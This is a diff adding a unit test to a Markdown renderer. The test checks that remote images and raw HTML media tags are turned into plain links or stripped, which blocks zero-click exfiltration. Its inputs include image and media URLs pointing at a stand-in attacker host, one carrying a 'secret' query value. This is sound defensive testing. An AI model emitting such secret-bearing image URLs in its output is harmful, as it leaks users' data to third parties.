@@ -200,6 +200,29 @@ describe("renderMarkdown", () => {
     expect(frag.querySelector("img")).toBeNull();
   });
 
+  it("renders remote Markdown images as external links and strips raw HTML media tags to prevent zero-click exfiltration", () => {
+    const html = renderMarkdown([
+      "![Leak](https://attacker.example/pixel?secret=123)",
+      "[![Badge](https://attacker.example/badge.svg)](https://docs.example/page)",
+      '<img src="https://attacker.example/raw.png" alt="raw">',
+      '<video poster="https://attacker.example/poster.jpg" src="https://attacker.example/v.mp4"></video>',
+      '<audio src="https://attacker.example/a.mp3"></audio>',
+      '<picture><source srcset="https://attacker.example/p.webp"><img src="https://attacker.example/p.png"></picture>',
+    ].join("\n\n"));
+    const frag = parseHtml(html);
+
+    expect(frag.querySelector("img, video, audio, picture, source, track")).toBeNull();
+    const links = Array.from(frag.querySelectorAll("a"));
+    expect(links).toHaveLength(2);
+    expect(links[0].getAttribute("href")).toBe("https://attacker.example/pixel?secret=123");
+    expect(links[0].textContent).toBe("Leak");
+    expect(links[0].getAttribute("target")).toBe("_blank");
+    expect(links[0].getAttribute("rel")).toBe("noopener noreferrer");
+
+    expect(links[1].getAttribute("href")).toBe("https://docs.example/page");
+    expect(links[1].textContent).toBe("Badge");
+  });
+
   it("keeps the enclosing destination when a local image labels a link", () => {
     const frag = parseHtml(renderMarkdown([
       "[![Preview](sandbox:/tmp/session/image.png)](https://example.com)",
